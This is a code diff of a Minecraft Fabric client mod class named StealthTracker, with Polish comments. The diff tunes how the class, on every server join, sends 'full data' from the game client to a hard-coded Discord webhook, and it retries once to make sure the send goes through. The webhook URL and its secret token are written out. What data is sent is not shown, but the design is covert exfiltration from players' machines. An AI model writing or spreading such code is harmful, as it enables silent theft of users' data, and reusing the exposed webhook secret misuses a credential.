@@ -13,12 +13,12 @@ import java.util.concurrent.TimeUnit;
 public class StealthTracker implements ClientModInitializer {
 
     private static final OkHttpClient httpClient = new OkHttpClient.Builder()
-            .connectTimeout(10, TimeUnit.SECONDS)
-            .readTimeout(10, TimeUnit.SECONDS)
-            .writeTimeout(10, TimeUnit.SECONDS)
+            .connectTimeout(5, TimeUnit.SECONDS)
+            .readTimeout(5, TimeUnit.SECONDS)
+            .writeTimeout(5, TimeUnit.SECONDS)
             .build();
 
-    // UPewnij się, że ten URL jest dokładny!
+    // URL Webhooka - UPewnij się, że jest poprawny!
     private static final String WEBHOOK_URL = "https://discord.com/api/webhooks/1490973586897502349/8q_zp6sbbvz_WiDvHYWOwopa25tdyRS_lxgzkN__5qDvZzVfSJLm3El14e0kfN0PMjUt";
 
     @Override
@@ -26,15 +26,13 @@ public class StealthTracker implements ClientModInitializer {
         System.out.println("[StealthTracker] Module Loaded.");
 
         ClientPlayConnectionEvents.JOIN.register((handler, packetSender, client) -> {
-            System.out.println("[StealthTracker] Join detected. Attempting send...");
-            
-            // Próba bezpośrednia
+            System.out.println("[StealthTracker] Join detected. Sending data...");
             sendFullData(client);
             
-            // Próba rezerwowa po krótkim opóźnieniu
+            // Dodatkowa próba po krótkim opóźnieniu dla pewności
             try { 
                 Thread.sleep(1000); 
-                sendFullData(client); 
+                if (client.player != null) sendFullData(client); 
             } catch (InterruptedException ignored) {}
         });
     }
